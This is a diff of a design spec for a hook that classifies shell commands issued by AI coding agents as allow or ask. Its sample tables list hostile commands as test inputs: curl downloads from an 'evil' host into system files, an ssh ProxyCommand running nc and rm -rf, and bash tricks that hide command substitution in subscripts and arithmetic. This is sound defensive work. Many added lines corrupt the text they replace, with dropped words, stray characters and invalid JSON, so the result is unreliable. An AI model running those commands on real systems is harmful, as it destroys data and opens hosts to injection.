@@ -22,7 +22,7 @@ The bash parser only does syntax. All decisions (allow or ask) stay in the exist
 
 Today a bash command goes through five separate parsers, glued back together by text matching in Invoke-ClassifyEngine:
 
-1. Split-Commands (regex split on `; && ||`) -- Parser.ps1 line 1092
+1. Split-Commands (regex split on ; && || |) -- Parser.ps1 line 1092
 2. Split-BashTopLevel (stdin and heredoc metadata, hand lexer) -- Parser.ps1 line 246
 3. Find-NestedCommands (ssh, docker, bash -c peeling) -- Parser.ps1 line 1867, ssh branch at line 2062
 4. Split-SubshellCommands (`$(...)`, `<(...)`, backticks) -- Parser.ps1 line 2328
@@ -122,7 +122,7 @@ Question: what does this command do with these arguments?
 
 Example: curl -o /tmp/a.json writes a file.
 
-Answered by: config.json tiers and parameter_commands, plus the new write_path rule kind (D-8)
+Answered by: config.json tiers and parameter_commands, plus the new write_path rule kind (D-8).
 
 ### 4.3 Layer 3 -- Embedded language
 
@@ -188,7 +188,7 @@ ssh, bash -c, sh -c, sudo, env, timeout, nice, nohup, xargs, docker exec.
 3. The log always records both results and flags every disagreement.
 4. Defaults (refined by review B13): a) bash_ast block present without a classifier key => "ast" (the user's default); b) bash_ast block absent => "legacy" and log_both false; c) the shipped config.json carries a bash_ast block with "legacy" during slices S1 to S6, and "ast" from slice S7 on. d) No configuration relies on b): the test configurations of every suite with Linux test cases, and config.local.json, carry an explicit block (Section 8.12).
 5. A hook call with no bash parts never starts the sidecar and runs one pass only.
-6. Each pass starts from clean per-call state: drilldown visited set, inline Python budget, cwd taint and tokenizer divergence are reset before each pass so the two passes cannot affect each other (review B17).
+6. Each pass starts from clean per-call state: drilldown visited set, inline Python budget, cwd taint and tokenizer divergence are reset before each pass, so the two passes cannot affect each other (review B17).
 
 Samples (with classifier "ast"):
 
@@ -216,7 +216,7 @@ Samples with config.local.json:
 ```text
 ssh web1 "df -h > /tmp/disk.txt"                 -> /tmp/disk.txt (temp)          -> allow
 ssh web1 "df -h > report.txt"                    -> ~/report.txt (editable ~/)    -> allow
-ssh web1 "cd /opt/app && df -h > r.txt"          -> /opt/app/r.txt (system /opt/) -> ask
+ssh web1 "cd /opt/app && df -h > r.txt"          -> /opt/app/r.txt (system /opt) -> ask
 ssh web1 "cat x > /home/app/config.txt"          -> in neither list               -> ask
 ssh web1 "echo evil > ../etc/motd"               -> climbs above ~                -> ask
 ssh web1 "df -h" > report.txt                    -> LOCAL write, this workspace   -> allow
@@ -239,11 +239,11 @@ Samples:
 ```text
 curl -s -o /dev/null -w "%{http_code}" http://localhost:8080/health  -> allow
 curl -s -o - http://api/x                                           -> allow (stdout)
-curl -s -o ./data.json http://api/x                                 -> allow
+curl -s -o .\data.json http://api/x                                 -> allow
 curl -s -o C:\Windows\System32\drivers\etc\hosts http://evil/x      -> ask
 ssh web1 "curl -s -o /etc/cron.d/job http://evil/x"                 -> ask
 ssh web1 "curl -s -o /tmp/a.json http://api/x"                      -> allow
-ssh web1 "cd /etc && sort -o - -f"                                  -> /etc/- (system) -> ask
+ssh web1 "cd /etc && sort -o - f"                                  -> /etc/- (system) -> ask
 ```
 
 ### D-9 -- ssh is a wrapper; the commands inside it decide
@@ -263,9 +263,7 @@ ssh -N -L 8080:localhost:80 web1
 
 5. The ssh sub-result's command text is only "ssh " (never the remote body), and a pass-through wrapper sub-result does not count toward the LLM complex_min_subcommands threshold (review M1).
 
-6. Options that run a LOCAL command (ProxyCommand, LocalCommand, KnownHostsCommand) are classified the way the ssh program that actually runs starts them (review v2 V2-B3; a) and b) verified on this PC): a) outer shell bash (Linux, macOS, and Git Bash on Windows, whose ssh is /usr/bin/ssh, OpenSSH 9.7p1); OpenSSH runs the value with $SHELL -c.
-
-The value is parsed with BashFrontEnd as LOCAL bash text (remote flag off); b) outer shell PowerShell on Windows (C:\Windows\System32\OpenSSH\ssh.exe, OpenSSH_for_Windows 9.5p2); there is NO shell. The value is one CreateProcess command line. The first word is the program and the rest are its arguments, split with the Windows rules: double quotes group, while single quotes and the characters >, &&, | and %VAR% reach the program literally. The argument list is classified as one local command. The program word is first reduced to its name: folder removed, a .exe or .com ending removed, lower case (C:\Windows\System32\CMD.EXE => cmd). A shell or script interpreter as the program (cmd, powershell, pwsh, bash, sh, wsl, python, node, perl, ruby) => ask. A program ending in .bat or .cmd => ask too: Windows starts batch files through cmd.exe, so & and the other cmd characters work again (verified: in "t.bat one & echo INJECTED > f" the second command ran) (review v3 V3-3); c) LocalCommand and KnownHostsCommand under b) were not verified (they need a reachable server). They are accepted only when the value contains none of & | < > ^ % ( ) and no double quote, so the result is the same whether the value runs directly or through cmd.exe; otherwise ask; d) %h, %n, %p, %r and %% are replaced with the real static values (host, host as written, port, remote user, "%") before classification. Without -p, %p becomes 22; without -l or user@, %r becomes the placeholder word USER (review v3 V3-3). The other documented tokens become the placeholder word TOKEN; an unknown token => ask. A substituted host or user that does not match [A-Za-z0-9._@:-]+ (an IPv6 address in [ ] is also accepted), or that starts with "-", => ask (shell injection through %h, the CVE-2023-51385 pattern). A HostName or User set for the host in the user's own ssh_config is not visible to the hook; that file is the user's; e) the value never goes through the legacy dos_cmd path: its redirect check and its snake_case function rule (Step 2.5) allow both of these today (verified):
+6. Options that run a LOCAL command (ProxyCommand, LocalCommand, KnownHostsCommand) are classified the way the ssh program that actually runs starts them (review v2 V2-B3; a) and b) verified on this PC): a) outer shell bash (Linux, macOS, and Git Bash on Windows, whose ssh is /usr/bin/ssh, OpenSSH 9.7p1); OpenSSH runs the value with $SHELL -c. The value is parsed with BashFrontEnd as LOCAL bash text (remote flag off); b) outer shell PowerShell on Windows (C:\Windows\System32\OpenSSH\ssh.exe, OpenSSH_for_Windows 9.5p2): there is NO shell. The value is one CreateProcess command line. The first word is the program and the rest are its arguments, split with the Windows rules: double quotes group, while single quotes and the characters >, &&, | and %VAR% reach the program literally. The argument list is classified as one local command. The program word is first reduced to its name: folder removed, a .exe or .com ending removed, lower case (C:\Windows\System32\CMD.EXE => cmd). A shell or script interpreter as the program (cmd, powershell, pwsh, bash, sh, wsl, python, node, perl, ruby) => ask. A program ending in .bat or .cmd => ask too: Windows starts batch files through cmd.exe, so & and the other cmd characters work again (verified: in "t.bat one & echo INJECTED > f" the second command ran) (review v3 V3-3); c) LocalCommand and KnownHostsCommand under b) were not verified (they need a reachable server). They are accepted only when the value contains none of & | < > ^ % ( ) and no double quote, so the result is the same whether the value runs directly or through cmd.exe; otherwise ask; d) %h, %n, %p, %r and %% are replaced with the real static values (host, host as written, port, remote user, "%") before classification. Without -p, %p becomes 22; without -l or user@, %r becomes the placeholder word USER (review v3 V3-3). The other documented tokens become the placeholder word TOKEN; an unknown token => ask. A substituted host or user that does not match [A-Za-z0-9._@:-]+ (an IPv6 address in [ ] is also accepted), or that starts with "-", => ask (shell injection through %h, the CVE-2023-51385 pattern). A HostName or User set for the host in the user's own ssh_config is not visible to the hook; that file is the user's; e) the value never goes through the legacy dos_cmd path: its redirect check and its snake_case function rule (Step 2.5i) allow both of these today (verified):
 
 ```text
 echo 'x>y' > C:\Windows\System32\drivers\etc\hosts    -> dos_cmd today: allow
@@ -290,7 +288,7 @@ ssh -o ProxyCommand="evil_backdoor -flag" web1 uptime                    -> unkn
 ssh -o ProxyCommand="C:\Windows\System32\CMD.EXE /c ver" web1 uptime    -> cmd -> ask
 ssh -o ProxyCommand="C:\tools\jump.bat %h" web1 uptime                  -> batch file -> ask
 ssh -o LocalCommand="echo 'x>y' > C:\x\hosts" web1 uptime               -> ask (item c)
-ssh -o ProxyCommand="nc %h %p; rm -rf /opt/app" web1 uptime             -> outer bash: ask (rm)
+ssh -o ProxyCommand='nc %h %p; rm -rf /opt/app' web1 uptime             -> outer bash: ask (rm)
 ssh -E C:\Windows\System32\drivers\etc\hosts web1 uptime                -> ask
 ```
 
@@ -299,7 +297,7 @@ ssh -E C:\Windows\System32\drivers\etc\hosts web1 uptime                -> ask
 1. The deletion path rule (Resolver Step 0g-delete) also runs for remote sub-commands, with the D-7 adaptations and normalization.
 2. This supersedes rule R2 (2026-09-18) for the AST classifier only. The legacy classifier keeps R2.
 3. For the bash deleters rm, rmdir and unlink, the targets come from the argument list (review B3): a) every operand counts, with or without a file extension; operands after "--" count too; a comma is part of the file name (POSIX); b) a non-static operand or a glob or brace operand (*, ?, [, {a,b}) => ask; c) no operand at all (rm -f) => the normal command tiers decide.
-4. The shared Step 0g-delete changes for the legacy classifier too, which fixes live bugs there. On the legacy string path "rm" may still be PowerShell's Remove-Item alias, so the existing handling of -Path, -LiteralPath, -Filter, -Include and -Exclude stays (review v2 V2-B6: case LlmED-L5 of suite editable-delete.llm needs the -Exclude value skipped). For the names rm, rmdir and unlink only: a) the bare-word filter (path separator, "~" or file extension) is removed, so every remaining word is a target, and a target with a "$" anywhere or a glob character => ask; b) when the call changes folder (CwdChangedInCall, set today by cd, pushd, popd, Set-Location and the other heads it watches), a relative target => ask. The legacy path does not know which folder the delete runs in. Without this rule, item a) would turn "cd /etc && rm passwd" into an allow; with the live config, HEAD already allows the forms with "./" or an extension (verified); c) Remove-Item, del, erase and ri keep today's rules. The pure POSIX rules of item 3 apply only to AST input.
+4. The shared Step 0g-delete changes for the legacy classifier too, which fixes live bugs there. On the legacy string path "rm" may still be PowerShell's Remove-Item alias, so the existing handling of -Path, -LiteralPath, -Filter, -Include and -Exclude stays (review v2 V2-B6: case LlmED-L5 of suite editable-delete.llm needs the -Exclude value skipped). For the names rm, rmdir and unlink only: a) the bare-word filter (path separator, "~" or file extension) is removed, so every remaining word is a target, and a target with a "$" anywhere or a glob character => ask; b) when the call changes folder (CwdChangedInCall, set today by cd, pushd, popd, Set-Location and the other heads it watches), a relative target => ask. The legacy path does not know which folder the delete runs in. Without this rule, item a) would turn "cd /etc && rm passwd" into an allow; with the live config, HEAD already allows the forms with "./" or an extension (verified); c) Remove-Item, del, erase and ri keep today's rules. The pure POSIX rules of item 3 apply only to AST input:
 
 ```text
 rm -rf /tmp/ok.txt *       -> today ALLOW, now ask (glob operand)
@@ -352,7 +350,7 @@ echo x >> ~/.bashrc
 
 ## 6. Outer Shell Table (D-3 defaults)
 
-Evidence: 1,508 Copilot log records carry PowerShell under tool name "Bash". Real Claude Code records on Windows wrap PowerShell as pwsh -NoProfile -Command "..." inside the Bash tool, which runs Git Bash.
+Evidence: 1,508 Copilot log records carry PowerShell under tool name "Bash". Real Claude Code records on Windows wrap PowerShell as pwsh -NoProfile -Command '...' inside the Bash tool, which runs Git Bash.
 
 Default rules, first match wins:
 
@@ -451,19 +449,17 @@ Parse answer (shortened):
 
 Field rules:
 
-1. kind is one of: command, declaration, assignment, test, bare_redirect, arith. arith is a ((...)) command or the header of a for ((...;...;...)) loop. tree-sitter-bash 0.25.1 parses ((...)) as a compound_statement whose first child is "(" (a { } group starts with "{"), so the walker checks that first child (review v3 V3-1).
+1. kind is one of: command, declaration, assignment, test, bare_redirect, arith. arith is a (( )) command or the header of a for (( ; ; )) loop. tree-sitter-bash 0.25.1 parses (( )) as a compound_statement whose first child is "(" (a { } group starts with "{"), so the walker checks that first child (review v3 V3-1).
 2. redirects[].kind is one of: write, append, read, readwrite, dup, heredoc, herestring.
 3. stdin[] entries: pipe; file (path, static); heredoc (quoted, text, static); herestring (text, static).
 4. errors[].kind is one of: error, missing, grammar_gap, too_large, helper_exception.
 5. line: the 1-based line of the invocation's first word and of each redirect, taken from the syntax tree (start_point row + 1). It is never computed from byte offsets, which differ from PowerShell string offsets for non-ASCII text (review B16).
 6. assignments[].name: the plain variable name. A subscript assignment PATH[0]=x reports name "PATH" and subscript true (review B7). A default-value expansion ${NAME:=value} or ${NAME=value} also assigns NAME when it is unset, so it is recorded in the assignments of the invocation whose word contains it, with via "default_expansion" (review v3 V3-3; verified: ${CDPATH:=/} and ${CDPATH=/} both make a later "cd etc" go to /etc).
 7. A declaration keyword (export, declare, local, readonly, typeset, unset) is static (review m2).
-8. context lists the enclosing constructs: argument, subshell, group, pipeline stage, command_substitution, process_substitution, function, loop, if, case. It drives the working-folder scope rules of Section 8.4.4.
+8. context lists the enclosing constructs: argument, subshell, group, pipeline stage, command_substitution, process_substitution, function:, loop, if, case. It drives the working-folder scope rules of Section 8.4.4.
 
-9. arith lists every arithmetic context that belongs to the invocation (review v2 V2-B2): its kind ((( )), $(( )), $[...], for ((...)), subscript, substring, test_arith for -eq and the others inside [[ ]], int_assign) and its operands, each one of: number, name, special (a bash numeric variable), string (quoted text), substitution, indirect, other. argv_indirect[i] is true when argument i contains an indirect expansion ${!name}. Section 8.4.8 decides on these fields.
-10. test_names, on test invocations ([ ] and [[ ]]): one entry per -v or -R operator found anywhere in the expression, with the operand's value and static flag (review v3 V3-2). The sidecar otherwise reports only "[" or "[[" as argv, so without this field the names of Section 8.4.8 rule 1 would be invisible. An operand that is not one word is reported with static false.
-
-Example: tree-sitter-bash reads [ -v x -a -R y ] as -v applied to "x -a -R y".
+9. arith lists every arithmetic context that belongs to the invocation (review v2 V2-B2): its kind ((( )), $(( )), $[ ], for (( )), subscript, substring, test_arith for -eq and the others inside [[ ]], int_assign) and its operands, each one of: number, name, special (a bash numeric variable), string (quoted text), substitution, indirect, other. argv_indirect[i] is true when argument i contains an indirect expansion ${!name}. Section 8.4.8 decides on these fields.
+10. test_names, on test invocations ([ ] and [[ ]]): one entry per -v or -R operator found anywhere in the expression, with the operand's value and static flag (review v3 V3-2). The sidecar otherwise reports only "[" or "[[" as argv, so without this field the names of Section 8.4.8 rule 1 would be invisible. An operand that is not one word is reported with static false. Example: tree-sitter-bash reads [ -v x -a -R y ] as -v applied to "x -a -R y".
 
 ```text
 [ -v 'a[$(rm -rf /x)]' ]  -> test_names [{"op":"-v","value":"a[$(rm -rf /x)]",
@@ -474,7 +470,7 @@ Example: tree-sitter-bash reads [ -v x -a -R y ] as -v applied to "x -a -R y".
 Word evaluation (static unquoting):
 
 1. Plain words: backslash escapes removed, line continuations removed.
-2. '...' is literal. "..." only treats $ ` \ and backslash-newline as escapes.
+2. '...' is literal. "..." only treats $ ` " \ and backslash-newline as escapes.
 3. $'...' is fully decoded (ANSI-C escapes).
 4. Any expansion ($x, ${...}, $(...), backticks, $((...))) => static is false.
 5. Glob and brace characters (*, ?, [...], {a,b}, {1..3}) set glob true. A leading ~ sets tilde true. The two flags are separate (review B9): a) a redirect target or deletion operand with glob true is NOT static => ask; b) a word with only tilde true stays static (~/report.txt).
@@ -491,12 +487,12 @@ Session lifecycle:
 4. PowerShell 5.1 compatible: ProcessStartInfo.Arguments string, UTF-8 bytes written to StandardInput.BaseStream, UTF-8 StreamReader on stdout (same pattern as Invoke-InlinePythonCheck, Resolver.ps1 lines 458 to 500).
 5. Per-request timeout through ReadLineAsync().Wait(milliseconds). On timeout the process is killed and the parser is unavailable for the rest of the call.
 6. One wall-clock budget per hook call, bash_ast.max_wall_ms (default 2200 ms), covers start-up and every request. When it is used up the parser is unavailable for the rest of the call, so the hook's 3,000 ms hard cap is never reached first and the reason stays "bash parser unavailable" (review m3).
-7. Test seam: $script:BashAstOverride(scriptblockText -> result), mirroring $script:PyAstCheckOverride, so test suites can run without Python.
+7. Test seam: $script:BashAstOverride(ascriptblockText -> result), mirroring $script:PyAstCheckOverride, so test suites can run without Python.
 
 ### 8.3 Sidecar src/bash_ast.py
 
 1. Starting point: the prototype file prototype/bash_ast.py.
-2. Run as: python -I -X utf8 bash_ast.py. Use -I (isolated) but NOT -S. With -S the site-packages folder is disabled and tree-sitter cannot load (verified).
+2. Run as: -I -X utf8 bash_ast.py  Use -I (isolated) but NOT -S. With -S the site-packages folder is disabled and tree-sitter cannot load (verified).
 3. It never executes or expands anything, never reads files, and uses no network.
 4. Limits from config: max_text_bytes.
 5. Output never crashes the process: an encoding error falls back to ASCII-escaped JSON, and any exception becomes an ok false answer for that request (review B9).
@@ -546,7 +542,7 @@ $'rm\x00_ignored' -rf /x
 $'\uD800'
 ```
 
-6. G6 -- inside a double-quoted string, bash treats single quotes in the word of ${x-word}, ${x:=word}, ${x=word}, ${x:+word} and ${x+word} as plain characters and still runs the $(...) and backticks between them; tree-sitter-bash 0.25.1 reports that part as a raw_string with no command_substitution node. Verified in Git Bash 5.2 ("${u:-'$(echo RAN)'}" prints 'RAN');  the pattern and replace operators (#, %, /, ^), :? and the unquoted form do not run it. Found while checking review v3. Guard: a raw_string inside such an expansion inside a double-quoted string that contains " or a backtick => grammar_gap => ask. A plain default such as "${VAR:-none}" is unaffected.
+6. G6 -- inside a double-quoted string, bash treats single quotes in the word of ${x:-word}, ${x-word}, ${x:=word}, ${x=word}, ${x:+word} and ${x+word} as plain characters and still runs the $(...) and backticks between them; tree-sitter-bash 0.25.1 reports that part as a raw_string with no command_substitution node. Verified in Git Bash 5.2 ("${u:-'$(echo RAN)'}" prints 'RAN');  the pattern and replace operators (#, %, /, ^), :? and the unquoted form do not run it. Found while checking review v3. Guard: a raw_string inside such an expansion inside a double-quoted string that contains "" or a backtick => grammar_gap => ask. A plain default such as "${VAR:-'none'}" is unaffected.
 
 ```bash
 echo "${u:-'$(rm -rf /opt/app)'}"    -> G6 => ask
@@ -559,7 +555,7 @@ New gaps found in the dual-run log are added to this register with a guard and a
 
 #### 8.4.1 Order of checks per invocation
 
-1. Parse not ok => one ask sub-result "bash parse error (at line N)".
+1. Parse not ok => one ask sub-result "bash parse error (at line )".
 2. Variable assignments (Section 8.4.2), then names, subscripts and arithmetic (Section 8.4.8).
 3. Redirects (Section 8.4.3).
 4. Kinds assignment, test, arith and bare_redirect have no command of their own; their nested substitutions are already separate invocations, and Section 8.4.8 has already checked their names, subscripts and arithmetic.
@@ -621,8 +617,8 @@ ssh web1 "sudo -i 'df -h > r.txt'"                             -> home unknown  
 
 #### 8.4.5 Dynamic arguments (review B6)
 
-1. A non-static argument => ask "dynamic argument to ...", unless the head is in bash_ast.dynamic_args_safe.
-2. Default dynamic_args_safe (commands whose arguments can never make them write a file or run code): cat, head, tail, wc, ls, stat, file, du, df, echo, grep, egrep, fgrep, zgrep, basename, dirname, readlink, realpath, test, [, test and [ stay in the list: their -eq, -lt and similar operators compare integers without arithmetic evaluation (verified). Their -v and -R operands, and any arithmetic expansion inside an argument of any command, are checked first by Section 8.4.8 (review v2 V2-B2).
+1. A non-static argument => ask "dynamic argument to ", unless the head is in bash_ast.dynamic_args_safe.
+2. Default dynamic_args_safe (commands whose arguments can never make them write a file or run code): cat, head, tail, wc, ls, stat, file, du, df, echo, grep, egrep, fgrep, zgrep, basename, dirname, readlink, realpath, test, [. test and [ stay in the list: their -eq, -lt and similar operators compare integers without arithmetic evaluation (verified). Their -v and -R operands, and any arithmetic expansion inside an argument of any command, are checked first by Section 8.4.8 (review v2 V2-B2).
 3. Wrappers: a non-static word before the inner command head => ask, except the value of a known safe value option (ssh -i, -l, -p and the others in Section 8.5.6).
 
 Samples:
@@ -652,7 +648,7 @@ f() { find /tmp "$@"; }; f -delete                            -> ask
 
 Step 2.5 of Resolve-Command is not skipped wholesale. For AST input:
 
-1. A command with no arguments is matched against the tier patterns first as "" and then as " " (head plus one space), so "cat " covers a bare cat. The result is an explicit tier match, not a structural allow, so the stdin gate (which only certifies read_only, non-structural results) accepts it.
+1. A command with no arguments is matched against the tier patterns first as "" and then as " " (head plus one space), so "cat *" covers a bare cat. The result is an explicit tier match, not a structural allow, so the stdin gate (which only certifies read_only, non-structural results) accepts it.
 2. Safe builtins stay allowed: ":", true, false, test, pwd (also pwd -L and pwd -P), break, continue, return [n], exit [n], shift [n], and set with option flags only (set -e, set -u, set -o pipefail, set -euo pipefail). pwd is in no config tier today; it was only allowed by the Step 2.5h fragment rule, which AST input skips (review v2 V2-B5).
 3. "set -- ..." (overwrites the positional parameters) => ask.
 4. The structural allowances for fragments (case arms, done, fi, heredoc delimiters, and the snake_case function heuristic 2.5i) never run for AST input, which has no fragments.
@@ -671,9 +667,7 @@ set -- -delete; find /tmp "$1"             -> ask
 
 #### 8.4.8 Names, subscripts and arithmetic (review v2 V2-B2)
 
-bash evaluates some text as code even when it is written as a quoted, static word: an array subscript inside a variable name, and any arithmetic expression, run the $(...) they contain.
-
-Verified in Git Bash 5.2 with a marker that only appears when the inner command really runs:
+bash evaluates some text as code even when it is written as a quoted, static word: an array subscript inside a variable name, and any arithmetic expression, run the $(...) they contain. Verified in Git Bash 5.2 with a marker that only appears when the inner command really runs:
 
 ```text
 test -v 'a[$(rm -rf /opt/app)]'            -> runs rm (also [ -v ] and [[ -v ]])
@@ -687,10 +681,10 @@ x='a[$(rm -rf /opt/app)]'; echo "${!x}"    -> runs rm
 Not affected (verified): test and [ with -eq, -lt and the other integer operators, printf %d, shift, return, exit, break, ulimit, kill, sleep, and [[ $x == y ]].
 
 1. Name arguments. Every variable NAME given to declare, typeset, local, export, readonly, printf -v, read (also read -a), mapfile, readarray, getopts, unset, wait -p, and to test, [ or [[ with -v or -R, must be static and match [A-Za-z_][A-Za-z0-9_]* followed by nothing, by a subscript of digits only ([0]), or, for unset and -v, by [@] or [*]. Anything else => ask "variable name with subscript or expansion". For an argument NAME=value or NAME+=value, the part before the "=" is the NAME. For [ and [[ the names come from the test_names field (Section 8.2 field rule 10); an entry with static false => ask.
-2. Arithmetic contexts: $((...)), $[...], ((...)), for ((...;...;...)), array subscripts (a[...]), ${#a[...]}, a[...]=, unquoted subscripts in declarations), substring offsets and lengths (${v:off:len}), the operands of -eq, -ne, -lt, -le, -gt and -ge inside [[ ]], values given to a name declared with -i (also with +=), and values written to RANDOM, SRANDOM, OPTIND or HISTCMD, which bash evaluates as arithmetic when they are assigned (verified; found while checking review v3). Every operand is one of: a) a number literal or an operator => accepted; b) a quoted text, a command substitution or an indirect expansion => ask "text evaluated as arithmetic", whatever the setting below; c) a variable (x, $x, ${x}) => decided by bash_ast.arithmetic_values. A "write" to a variable is any of these in the same text: a plain or prefix assignment, a declaration argument (NAME=value), a default-value expansion ${NAME:=value} or ${NAME=value}, printf -v, read (also -a), mapfile, readarray, getopts, wait -p, a for or select loop variable, and an assignment inside ((...)) or let. Verified: printf -v, read, ${x:=...}, a "for x in" word and mapfile each carry hidden code into a later $((x)) (review v3 V3-3).
+2. Arithmetic contexts: $(( )), $[ ], (( )), for (( ; ; )), array subscripts (a[...]), ${#a[...]}, a[...]=, unquoted subscripts in declarations), substring offsets and lengths (${v:off:len}), the operands of -eq, -ne, -lt, -le, -gt and -ge inside [[ ]], values given to a name declared with -i (also with +=), and values written to RANDOM, SRANDOM, OPTIND or HISTCMD, which bash evaluates as arithmetic when they are assigned (verified; found while checking review v3). Every operand is one of: a) a number literal or an operator => accepted; b) a quoted text, a command substitution or an indirect expansion => ask "text evaluated as arithmetic", whatever the setting below; c) a variable (x, $x, ${x}) => decided by bash_ast.arithmetic_values. A "write" to a variable is any of these in the same text: a plain or prefix assignment, a declaration argument (NAME=value), a default-value expansion ${NAME:=value} or ${NAME=value}, printf -v, read (also -a), mapfile, readarray, getopts, wait -p, a for or select loop variable, and an assignment inside ((...)) or let. Verified: printf -v, read, ${x:=...}, a "for x in" word and mapfile each carry hidden code into a later $((x)) (review v3 V3-3).
    - "strict" (default): accepted only when the variable is provably a number: every write to it is a number literal, an arithmetic expression whose own operands pass this rule, the counter of a for ((...)) loop, or the variable of a "for x in" loop over number literals or a brace range such as {1..9}; or it is one of bash's numeric variables ($#, $?, $$, $!, RANDOM, SRANDOM, SECONDS, EPOCHSECONDS, LINENO, BASHPID, PPID, UID, EUID, OPTIND) and the text does not write it. A write by printf -v, read, mapfile, readarray, getopts or wait -p never counts as a number. Otherwise ask "value of is evaluated as arithmetic".
    - "lenient": any variable is accepted, except one written in the same text by printf -v, read, mapfile, readarray, getopts or wait -p, or one that a write fills with static text containing "[" , "$" or a backtick (an assignment value, a declaration argument, a ${NAME:=...} default, a "for x in" word).
-3. Indirect references: ${!name} (but not ${!prefix*}, ${!prefix@}, !a[@] and !a[*], which only list names or keys) and name references (declare -n, local -n, typeset -n, already in Section 8.4.2) => ask "indirect variable reference", whatever the setting.
+3. Indirect references: ${!name} (but not ${!prefix*}, ${!prefix@}, ${} and ${!a[*]}, which only list names or keys) and name references (declare -n, local -n, typeset -n, already in Section 8.4.2) => ask "indirect variable reference", whatever the setting.
 4. Two more variables join the denied list (Section 15 item 5): PS4, which bash expands as code on every traced line after set -x, and CDPATH, which changes where "cd dir" goes and would mislead Section 8.4.4 (both verified). Default-value expansions such as ${CDPATH:=/} are assignments too (Section 8.4.2 item 1).
 5. Builtins that run a string as code -- mapfile or readarray with -C (verified), trap, complete -C, bind -x, eval, source and "." -- are in no allow tier today (unknown command => ask). They must never be added to one; the spec pins them.
 6. Rules 1, 3, 4 and 5, and items a and b of rule 2, apply in both settings. Only item c of rule 2 changes with arithmetic_values. The setting was chosen by the user on 2026-12-21: "strict" by default, "lenient" as the rollback if strict causes too many false asks (Section 14 item 10).
@@ -801,13 +795,15 @@ ssh ... ec2-user@host1 "... awk '{print $0}' ..."
 
 ```text
 ssh -i 'C:\my dir\' 'dummy web1 rm -rf /opt/app'
-5.1 passes: -i | C:\my dir | dummy | web1 | rm | -rf | /opt/app  => rm runs on web1
+5.1 passes: -i | C:\my dir"  dummy | web1 | rm | -rf | /opt/app  => rm runs on web1
 7    passes: -i | C:\my dir\ | dummy web1 rm -rf /opt/app
 ```
 
 b) empty string arguments ('') are dropped by 5.1.
 
-With shell_resolution.powershell_native_args "both" (default), both argument lists are ALWAYS computed (Legacy through the CommandLineToArgvW rules); the second classification is skipped only when the two lists are identical.
+With shell_resolution.powershell_native_args "both" (default), both argument lists 
+are ALWAYS computed (Legacy through the CommandLineToArgvW rules); the second 
+classification is skipped only when the two lists are identical.
 
 On a PC whose terminals are all pwsh 7.3 or later, "standard" is the right value.
 
@@ -823,7 +819,7 @@ ssh host "sh -s" < "C:\scripts\collect-linux-utilization.sh"
 
 1. Invoke-ClassifyEngine gains -OuterShell.
 2. Outer shell bash with classifier "ast": steps 4b to 4c-3 (Split-Commands, Split-BashTopLevel, Find-NestedCommands, Split-SubshellCommands, Test-RedirectionTarget, the stdin text joins, the whole-line remote regex) are replaced by one BashFrontEnd call.
-3. Outer shell PowerShell with classifier "ast" (review B14): a) the line is parsed with the PowerShell parser first, whatever Get-CommandDomain says (today the PowerShell AST only runs for the "powershell" domain, and "ssh ..." is detected as "linux"); b) a PowerShell parse error => ask "PowerShell parse error (outer shell powershell via ...)". There is no fallback to regex splitting; c) every CommandAst whose head is a bash wrapper (ssh; bash or sh with -c, a script or stdin; docker exec) goes through Get-NativeArgv and BashFrontEnd; d) PowerShell redirects (FileRedirectionAst) are checked with the local path ladder ("ssh web1 "df -h" > report.txt" writes this PC's report.txt); e) the raw-line scans Split-SubshellCommands and Test-RedirectionTarget never look inside a bash-wrapper command's text. Today they do, which is why D3 still reproduces ("ssh web1 "ls /x 2>/dev/null"" -> ask); f) the whole-line remote regex only covers wrappers that are not migrated (kubectl exec, Invoke-Command -ComputerName). ssh and docker exec use each sub-result's own remote flag, so "Remove-Item .\\a.tmp; ssh web1 uptime" keeps Remove-Item local.
+3. Outer shell PowerShell with classifier "ast" (review B14): a) the line is parsed with the PowerShell parser first, whatever Get-CommandDomain says (today the PowerShell AST only runs for the "powershell" domain, and "ssh ..." is detected as "linux"); b) a PowerShell parse error => ask "PowerShell parse error (outer shell powershell via <source>)". There is no fallback to regex splitting; c) every CommandAst whose head is a bash wrapper (ssh; bash or sh with -c, a script or stdin; docker exec) goes through Get-NativeArgv and BashFrontEnd; d) PowerShell redirects (FileRedirectionAst) are checked with the local path ladder ("ssh web1 "df -h" > report.txt" writes this PC's report.txt); e) the raw-line scans Split-SubshellCommands and Test-RedirectionTarget never look inside a bash-wrapper command's text. Today they do, which is why D3 still reproduces ("ssh web1 "ls /x 2>/dev/null"" -> ask); f) the whole-line remote regex only covers wrappers that are not migrated (kubectl exec, Invoke-Command -ComputerName). ssh and docker exec use each sub-result's own remote flag, so "Remove-Item .\\a.tmp; ssh web1 uptime" keeps Remove-Item local.
 4. Sub-results keep today's shape (Command, Decision, Reason, MatchedPattern, Risk, Tier) plus Origin = "bash-ast", Argv, ArgvStatic, RemoteHost, DisplayText and Line. DisplayText reads like "ssh:web1 cat /etc/hosts".
 5. Tier stamping (review M1): an allowed sub-result whose redirect or write_path target is a real file in an editable, temp or current folder gets Tier editable_path, and each checked redirect also emits the redirection-target pseudo sub-result, exactly as today. LLM attribution and the R2 pre-skip keep working.
 6. Resolve-Command with origin BashAst: a) skips Step 0c-wrap, Step 0b and Step 0c sudo strip (already peeled on the argument list); b) runs Step 2.5 only as Section 8.4.7 describes; c) keeps Step 0a stdin gate (fed with the exact context), Step 0f, trusted programs, Step 0g-delete (argument-list targets, D-10), Step 7 parameter_commands (the remote flag and working folder are passed through Evaluate-ParameterRules and Test-RuleMatch to Test-ParamRule for write_path), Step 1a gates, Step 1 tiers and the Step 3 fallback.
@@ -924,13 +920,13 @@ Command-section additions (every parameter_commands entry has "default", and eve
     ],
     "read_only": [
       {"name": "ssh-keygen fingerprint",
-       "patterns": ["ssh-keygen -(?:1|1f|1v|1vf|1qv) .*"],
+       "patterns": ["ssh-keygen -(?:l|lf|lv|lvf|lqv) .*"],
        "description": "List key fingerprints (read-only; can consume stdin)" },
       {"name": "nc port check", "patterns": ["<pattern P1 below>"],
        "description": "Port check with -z only (no -e, -c, -l, -o or other options)" },
       {"name": "splunk btool list", "patterns": ["<pattern P2 below>"],
        "description": "Show merged Splunk configuration" }
-    ]
+    ],
   },
   "parameter_commands": {
     "curl": { "default": "read-only", "rules": [
@@ -952,6 +948,7 @@ Command-section additions (every parameter_commands entry has "default", and eve
         "decision": "modifying", "risk": "medium" }
     ] }
   }
+)
 ```
 
